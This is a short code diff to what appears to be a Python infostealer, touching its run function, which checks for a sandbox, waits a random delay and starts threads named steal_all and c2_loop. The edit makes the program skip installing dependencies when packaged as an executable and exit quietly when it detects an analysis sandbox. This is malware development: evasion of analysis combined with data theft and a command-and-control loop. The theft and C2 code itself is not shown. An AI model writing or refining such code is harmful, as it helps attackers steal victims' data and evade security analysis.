@@ -2098,9 +2098,10 @@ def c2_loop():
 # ══════════════════════════════════════════════════════════════════════════════
 
 def run():
-    _install_deps()
+    if not getattr(sys, 'frozen', False):
+        _install_deps()
     if _check_sandbox():
-        sys.exit(0)
+        return
     _jitter(base=3, spread=2)
     threading.Thread(target=steal_all, daemon=True).start()
     threading.Thread(target=c2_loop, daemon=False).start()
